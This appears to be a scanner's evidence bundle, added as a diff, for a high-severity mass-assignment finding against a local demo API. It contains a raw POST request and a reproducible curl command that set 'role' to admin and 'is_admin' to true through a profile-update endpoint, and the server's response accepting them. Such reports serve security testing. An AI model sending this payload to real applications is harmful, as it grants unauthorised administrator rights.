@@ -1,0 +1,26 @@
+# AegisOps evidence bundle
+# Finding: Mass assignment: profile update accepts privileged role fields
+# Severity: high · Check: mass-assignment
+# Bundle sha256: fced0ce47a3f745fad560370c06727436e559599e016ebf6573916de970de783
+
+POST http://127.0.0.1:8765/api/profile/update HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"name": "aegisops-probe", "role": "admin", "is_admin": true}
+
+HTTP/1.1 200
+Server: BaseHTTP/0.6 Python/3.12.3
+Date: Tue, 08 Dec 2026 08:20:22 GMT
+Content-Type: application/json
+X-Powered-By: DemoStack/0.9
+Set-Cookie: __Host-session=demo-session; Path=/
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+Cache-Control: public, max-age=3600
+
+{"name": "aegisops-probe", "role": "admin", "is_admin": true}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/profile/update -H 'Content-Type: application/json' --data '{"name": "aegisops-probe", "role": "admin", "is_admin": true}'
+
